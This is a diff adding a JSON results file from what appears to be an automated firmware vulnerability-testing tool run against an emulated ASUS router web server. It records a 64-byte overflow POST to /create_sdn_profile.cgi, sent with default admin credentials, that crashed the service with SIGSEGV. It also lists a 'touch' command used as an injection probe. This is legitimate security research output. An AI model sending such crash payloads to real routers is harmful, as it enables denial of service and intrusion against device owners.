@@ -1,0 +1,290 @@
+{
+  "counts": {
+    "crash": 1,
+    "no-crash": 0,
+    "auth-required": 0,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0,
+    "observation-confirmed": 0,
+    "service-identity-failed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 1,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 1,
+  "positive": 1,
+  "control": {
+    "status": "no-crash",
+    "exit": null,
+    "signal": "",
+    "elapsed": 2.1,
+    "resp": "HTTP/1.0 200 OK\r\nServer: httpd/3.0\r\nx-frame-options: SAMEORIGIN\r\nx-xss-protection: 1; mode=block\r\nDate: Wed, 30 Dec 2026 09:03:51 GMT\r\nContent-Type: text/html\r\nConnection: close\r\n\r\n<HTML><HEAD><script>window.top.location.href='/Main_Login.asp';</script>\n</HEAD></HTML>\n",
+    "resp_full": "HTTP/1.0 200 OK\r\nServer: httpd/3.0\r\nx-frame-options: SAMEORIGIN\r\nx-xss-protection: 1; mode=block\r\nDate: Wed, 30 Dec 2026 09:03:51 GMT\r\nContent-Type: text/html\r\nConnection: close\r\n\r\n<HTML><HEAD><script>window.top.location.href='/Main_Login.asp';</script>\n</HEAD></HTML>\n",
+    "resp_len": 269,
+    "runtime": "chroot+qemu-arm",
+    "connected": true,
+    "sent": true,
+    "http_status": 200,
+    "transport": {
+      "connected": true,
+      "sent": true,
+      "stage": "read",
+      "http_status": 200,
+      "bytes": 269,
+      "content_length": null,
+      "truncated": false,
+      "elapsed_ms": 2055
+    },
+    "stderr": "",
+    "service_identity": {
+      "schema": "mango-service-identity/1",
+      "host": "127.0.0.1",
+      "port": 80,
+      "verified": true,
+      "expected_binaries": [
+        "/usr/sbin/httpd"
+      ],
+      "expected_binary_sha256": [
+        "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+      ],
+      "matched": [
+        {
+          "protocol": "tcp",
+          "address": "0.0.0.0",
+          "port": 80,
+          "state": "0A",
+          "inode": "220884",
+          "owner_pids": [
+            57961
+          ],
+          "owners": [
+            {
+              "pid": 57961,
+              "ppid": 57956,
+              "state": "S",
+              "start_time": 1798621430.22,
+              "target_binary": "/usr/sbin/httpd",
+              "binary_sha256": "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+            }
+          ]
+        }
+      ]
+    }
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "sub_8BCC0",
+      "address": "0x8bcc0",
+      "endpoint": "/create_sdn_profile.cgi",
+      "recipe_id": null,
+      "request_source": "generic",
+      "source": "sub_8B1E4",
+      "source_param": "input",
+      "sink": "fprintf",
+      "sink_category": "bof",
+      "via": "v6",
+      "verdict": "dynamic_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "sub_8BCC0",
+            "sink": "fprintf",
+            "sink_category": "bof",
+            "param": "input",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/create_sdn_profile.cgi",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "70",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46YWRtaW4="
+            },
+            "body": "input=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "input 塞 64 字节 数据"
+          },
+          "result": {
+            "status": "crash",
+            "exit": null,
+            "signal": "SIGSEGV",
+            "elapsed": 0.3,
+            "resp": "",
+            "resp_full": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "connected": true,
+            "sent": true,
+            "http_status": null,
+            "transport": {
+              "connected": true,
+              "sent": true,
+              "stage": "read",
+              "http_status": null,
+              "bytes": 0,
+              "content_length": null,
+              "truncated": false,
+              "elapsed_ms": 291
+            },
+            "stderr": "",
+            "child_crash": true,
+            "child_signal": "SIGSEGV",
+            "service_identity": {
+              "schema": "mango-service-identity/1",
+              "host": "127.0.0.1",
+              "port": 80,
+              "verified": true,
+              "expected_binaries": [
+                "/usr/sbin/httpd"
+              ],
+              "expected_binary_sha256": [
+                "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+              ],
+              "matched": [
+                {
+                  "protocol": "tcp",
+                  "address": "0.0.0.0",
+                  "port": 80,
+                  "state": "0A",
+                  "inode": "220884",
+                  "owner_pids": [
+                    57961
+                  ],
+                  "owners": [
+                    {
+                      "pid": 57961,
+                      "ppid": 57956,
+                      "state": "S",
+                      "start_time": 1798621430.22,
+                      "target_binary": "/usr/sbin/httpd",
+                      "binary_sha256": "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+                    }
+                  ]
+                }
+              ]
+            }
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "armel",
+    "runtime": "chroot+qemu-arm",
+    "binary": "/home/vboxuser/asus-strict-adapter/rootfs/usr/sbin/httpd",
+    "binary_sha256": "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "touch mb30dab311e",
+    "check": "mb30dab311e",
+    "check_search": true,
+    "short_check": "qb",
+    "one_shot": false,
+    "retry_on_error": true,
+    "rootfs": "/home/vboxuser/asus-strict-adapter/rootfs",
+    "host": "127.0.0.1",
+    "bootstrap_path": null,
+    "use_recipes": false,
+    "external_service": true,
+    "multicast_interface": null,
+    "child_signal_monitor": true,
+    "pre_request_scope": "per_request",
+    "caller_queue": true,
+    "service_identity_record": true,
+    "service_identity_gate": true,
+    "service_identity_expected": [
+      "/usr/sbin/httpd"
+    ],
+    "control_request": {
+      "method": "GET",
+      "path": "/login.cgi"
+    }
+  },
+  "generated_at": 1798621434.5816176,
+  "binary": "/home/vboxuser/asus-strict-adapter/rootfs/usr/sbin/httpd",
+  "service_identity_checks": [
+    {
+      "schema": "mango-service-identity/1",
+      "host": "127.0.0.1",
+      "port": 80,
+      "verified": true,
+      "expected_binaries": [
+        "/usr/sbin/httpd"
+      ],
+      "expected_binary_sha256": [
+        "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+      ],
+      "matched": [
+        {
+          "protocol": "tcp",
+          "address": "0.0.0.0",
+          "port": 80,
+          "state": "0A",
+          "inode": "220884",
+          "owner_pids": [
+            57961
+          ],
+          "owners": [
+            {
+              "pid": 57961,
+              "ppid": 57956,
+              "state": "S",
+              "start_time": 1798621430.22,
+              "target_binary": "/usr/sbin/httpd",
+              "binary_sha256": "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "schema": "mango-service-identity/1",
+      "host": "127.0.0.1",
+      "port": 80,
+      "verified": true,
+      "expected_binaries": [
+        "/usr/sbin/httpd"
+      ],
+      "expected_binary_sha256": [
+        "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+      ],
+      "matched": [
+        {
+          "protocol": "tcp",
+          "address": "0.0.0.0",
+          "port": 80,
+          "state": "0A",
+          "inode": "220884",
+          "owner_pids": [
+            57961
+          ],
+          "owners": [
+            {
+              "pid": 57961,
+              "ppid": 57956,
+              "state": "S",
+              "start_time": 1798621430.22,
+              "target_binary": "/usr/sbin/httpd",
+              "binary_sha256": "6fc4777807a68229712aeb3b128660ea03063de8ab0e0a73f0835aa029ad0e0a"
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
